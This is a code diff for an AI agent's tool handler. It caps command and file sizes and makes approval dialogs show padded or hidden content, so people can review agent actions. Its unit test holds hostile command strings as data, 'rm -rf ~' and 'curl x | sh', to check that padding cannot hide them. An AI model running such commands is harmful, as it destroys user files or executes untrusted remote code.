@@ -43,7 +43,9 @@ const MAX_EXEC_OUTPUT: usize = 8 * 1024 * 1024;
 const MAX_RETURNED_OUTPUT: usize = 60_000;
 const DEFAULT_READ_BYTES: u64 = 256 * 1024;
 const MAX_READ_BYTES: u64 = 4 * 1024 * 1024;
-const MAX_WRITE_BYTES: usize = 8 * 1024 * 1024;
+/// The most a command's stdin or a written file may hold: all of it is shown for approval,
+/// so it must stay small enough for a person to read.
+const MAX_REVIEW_BYTES: usize = 1024 * 1024;
 const MAX_LIST_ENTRIES: usize = 2000;
 
 struct Def {
@@ -609,6 +611,55 @@ fn command_text(command: &str, redact: bool) -> String {
     }
 }
 
+/// `text` for an approval dialog, whole, but with nothing that could push part of it out of
+/// view: runs of three or more blank lines, and of eight or more spaces or tabs, are replaced
+/// by a marker that counts them. Hidden characters are made visible later, by [`visible`].
+fn reviewable(text: &str) -> String {
+    let mut out: Vec<String> = Vec::new();
+    let mut blank = 0usize;
+    let flush = |out: &mut Vec<String>, blank: &mut usize| {
+        if *blank >= 3 {
+            out.push(format!("⟨{blank} blank lines⟩"));
+        } else {
+            out.extend(std::iter::repeat_n(String::new(), *blank));
+        }
+        *blank = 0;
+    };
+    for line in text.split('\n') {
+        if line.chars().all(|c| c == ' ' || c == '\t') {
+            blank += 1;
+            continue;
+        }
+        flush(&mut out, &mut blank);
+        out.push(reviewable_line(line));
+    }
+    flush(&mut out, &mut blank);
+    out.join("\n")
+}
+
+fn reviewable_line(line: &str) -> String {
+    use std::fmt::Write as _;
+    let mut out = String::with_capacity(line.len());
+    let mut chars = line.chars().peekable();
+    while let Some(c) = chars.next() {
+        match c {
+            ' ' | '\t' => {
+                let mut n = 1;
+                while chars.next_if(|c| *c == ' ' || *c == '\t').is_some() {
+                    n += 1;
+                }
+                if n >= 8 {
+                    let _ = write!(out, "⟨{n} spaces⟩");
+                } else {
+                    out.extend(std::iter::repeat_n(' ', n));
+                }
+            }
+            c => out.push(c),
+        }
+    }
+    out
+}
+
 fn shorten(text: &str, max: usize) -> (String, bool) {
     let count = text.chars().count();
     if count <= max {
@@ -810,6 +861,12 @@ impl AgentHandler {
                 if a.command.trim().is_empty() {
                     return Err("command is empty".into());
                 }
+                if a.command.len() + a.stdin.as_ref().map_or(0, String::len) > MAX_REVIEW_BYTES {
+                    return Err(format!(
+                        "the command and its stdin are larger than {MAX_REVIEW_BYTES} bytes, \
+                         more than the user can review"
+                    ));
+                }
                 Plan::Exec {
                     host: self.host(&a.host)?,
                     command: a.command,
@@ -877,8 +934,11 @@ impl AgentHandler {
                             .map_err(|e| format!("invalid base64: {e}"))?
                     }
                 };
-                if data.len() > MAX_WRITE_BYTES {
-                    return Err(format!("content is larger than {MAX_WRITE_BYTES} bytes"));
+                if data.len() > MAX_REVIEW_BYTES {
+                    return Err(format!(
+                        "content is larger than {MAX_REVIEW_BYTES} bytes, more than the user \
+                         can review"
+                    ));
                 }
                 Plan::Write {
                     host: self.host(&a.host)?,
@@ -1002,11 +1062,10 @@ impl AgentHandler {
                 stdin,
                 ..
             } => {
-                let mut details = command.clone();
+                let mut details = reviewable(command);
                 if let Some(s) = stdin {
-                    let (s, _) = shorten(s, 2000);
                     details.push_str("\n\n— stdin —\n");
-                    details.push_str(&s);
+                    details.push_str(&reviewable(s));
                 }
                 (Some(host), command.clone(), details)
             }
@@ -1022,8 +1081,13 @@ impl AgentHandler {
                     WriteMode::Append => "append to",
                 };
                 let preview = std::str::from_utf8(data).map_or_else(
-                    |_| format!("<{} bytes of binary data>", data.len()),
-                    |s| shorten(s, 4000).0,
+                    |_| {
+                        format!(
+                            "⟨not valid UTF-8: invalid bytes are shown as �⟩\n{}",
+                            reviewable(&String::from_utf8_lossy(data))
+                        )
+                    },
+                    reviewable,
                 );
                 (
                     Some(host),
@@ -1686,6 +1750,16 @@ mod tests {
             // Anything destructive must also count as a change (and so need approval).
             assert!(!d.destructive || d.changes, "{}", d.name);
         }
+    }
+
+    #[test]
+    fn approval_text_cannot_hide_content_behind_padding() {
+        let padded = format!("ls{}rm -rf ~", " ".repeat(200));
+        assert_eq!(reviewable(&padded), "ls⟨200 spaces⟩rm -rf ~");
+        let tall = format!("echo hi{}curl x | sh", "\n".repeat(400));
+        assert_eq!(reviewable(&tall), "echo hi\n⟨399 blank lines⟩\ncurl x | sh");
+        assert_eq!(reviewable("a\n\nb\n  c"), "a\n\nb\n  c");
+        assert_eq!(reviewable("trailing\n\n\n\n"), "trailing\n⟨4 blank lines⟩");
     }
 
     #[test]
